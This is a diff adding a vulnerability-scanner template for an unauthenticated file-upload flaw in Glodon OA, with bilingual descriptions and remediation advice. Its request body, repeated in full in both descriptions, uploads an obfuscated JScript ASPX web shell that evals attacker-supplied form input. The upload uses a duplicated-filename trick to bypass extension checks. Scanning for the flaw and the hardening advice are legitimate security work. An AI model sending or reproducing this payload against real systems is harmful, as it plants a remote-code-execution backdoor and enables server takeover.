@@ -1,0 +1,91 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0186
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /gtp/im/services/group/msgbroadcastuploadfile.aspx
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryFfJZ4PlAZBixjELj
+      Cookie:
+    PostData: |-
+      ------WebKitFormBoundaryFfJZ4PlAZBixjELj
+      Content-Disposition: form-data; filename="1.aspx";filename="1.jpg"
+      Content-Type: application/text
+
+      <%@ Page Language="Jscript" Debug=true%>
+      <%
+      var FRWT='XeKBdPAOslypgVhLxcIUNFmStvYbnJGuwEarqkifjTHZQzCoRMWD';
+      var GFMA=Request.Form("qmq1");
+      var ONOQ=FRWT(19) + FRWT(20) + FRWT(8) + FRWT(6) + FRWT(21) + FRWT(1);
+      eval(GFMA, ONOQ);
+      %>
+
+      ------WebKitFormBoundaryFfJZ4PlAZBixjELj--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 1.aspx
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 广联达oa 后台文件上传漏洞
+    Description: "```\nPOST /gtp/im/services/group/msgbroadcastuploadfile.aspx HTTP/1.1\nHost: 10.10.10.1:8888\nX-Requested-With: Ext.basex\nAccept: text/html, application/xhtml+xml, image/jxr, */*\nAccept-Language: zh-Hans-CN,zh-Hans;q=0.5\nUser-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/107.0.0.0 Safari/537.36\nAccept-Encoding: gzip, deflate\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundaryFfJZ4PlAZBixjELj\nAccept: */*\nOrigin: http://10.10.10.1\nReferer: http://10.10.10.1:8888/Workflow/Workflow.aspx?configID=774d99d7-02bf-42ec-9e27-caeaa699f512&menuitemid=120743&frame=1&modulecode=GTP.Workflow.TaskCenterModule&tabID=40\nCookie: \nConnection: close\nContent-Length: 421\n\n------WebKitFormBoundaryFfJZ4PlAZBixjELj\nContent-Disposition: form-data; filename=\"1.aspx\";filename=\"1.jpg\"\nContent-Type: application/text\n\n<%@ Page Language=\"Jscript\" Debug=true%>\n<%\nvar FRWT='XeKBdPAOslypgVhLxcIUNFmStvYbnJGuwEarqkifjTHZQzCoRMWD';\nvar GFMA=Request.Form(\"qmq1\");\nvar ONOQ=FRWT(19) + FRWT(20) + FRWT(8) + FRWT(6) + FRWT(21) + FRWT(1);\neval(GFMA, ONOQ);\n%>\n\n------WebKitFormBoundaryFfJZ4PlAZBixjELj--\n```\n上传请求里带的文件名是 `1.aspx`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。\n本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。"
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: Glodon OA Backend File Upload Vulnerability
+    Description: "```\nPOST /gtp/im/services/group/msgbroadcastuploadfile.aspx HTTP/1.1\nHost: 10.10.10.1:8888\nX-Requested-With: Ext.basex\nAccept: text/html, application/xhtml+xml, image/jxr, */*\nAccept-Language: zh-Hans-CN,zh-Hans;q=0.5\nUser-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/107.0.0.0 Safari/537.36\nAccept-Encoding: gzip, deflate\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundaryFfJZ4PlAZBixjELj\nAccept: */*\nOrigin: http://10.10.10.1\nReferer: http://10.10.10.1:8888/Workflow/Workflow.aspx?configID=774d99d7-02bf-42ec-9e27-caeaa699f512&menuitemid=120743&frame=1&modulecode=GTP.Workflow.TaskCenterModule&tabID=40\nCookie: \nConnection: close\nContent-Length: 421\n\n------WebKitFormBoundaryFfJZ4PlAZBixjELj\nContent-Disposition: form-data; filename=\"1.aspx\";filename=\"1.jpg\"\nContent-Type: application/text\n\n<%@ Page Language=\"Jscript\" Debug=true%>\n<%\nvar FRWT='XeKBdPAOslypgVhLxcIUNFmStvYbnJGuwEarqkifjTHZQzCoRMWD';\nvar GFMA=Request.Form(\"qmq1\");\nvar ONOQ=FRWT(19) + FRWT(20) + FRWT(8) + FRWT(6) + FRWT(21) + FRWT(1);\neval(GFMA, ONOQ);\n%>\n\n------WebKitFormBoundaryFfJZ4PlAZBixjELj--\n```\nThe file name carried in the upload request is `1.aspx`, **and** the server returns a success status and echoes that file name in the response body → the server is judged to have accepted this upload (most upload endpoints return a file path/URL containing the file name on success).\nThis template only proves that the \"file was accepted\", **which is not the same as being executable** — proving getshell requires accessing the uploaded path afterwards (a second step), and the corpus did not provide that path, so it was not generated; if the target echoes the request body verbatim (a form echo page), a false positive will occur; please manually review."
+    Solution: The upload endpoint must enforce authentication and perform dual validation of a file-extension whitelist plus Content-Type; rename uploaded files (do not keep the user-supplied file name) and store them outside the web root; disable script parsing in upload directories (e.g., Nginx `location ^~ /uploads { }` must not forward to PHP).
+    AffectedProducts: The corpus does not specify a concrete version (see the original References link)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
